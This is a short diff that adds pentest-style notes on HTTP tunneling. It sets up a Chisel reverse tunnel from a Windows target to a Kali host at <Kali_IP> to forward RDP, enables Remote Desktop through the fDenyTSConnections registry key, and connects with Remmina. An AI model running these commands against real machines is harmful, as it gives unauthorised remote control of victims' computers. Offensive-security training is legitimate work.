@@ -151,3 +151,13 @@ remmina --version
 4. Click **Connect**.
 
 > Successful completion grants full remote desktop graphical control of the target Windows host over the reverse tunneled connection.
+
+```
+HTTP Tunneling
+Install Chisel on Kali, Windows
+kali:chisel server -p 9090 --reverse
+windows:.\chisel.exe client <Kali_IP>:9090 R:3389:127.0.0.1:3389
+Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+Kali:sudo apt install remmina
+Add new connection profile on Remmina and connect.
+```
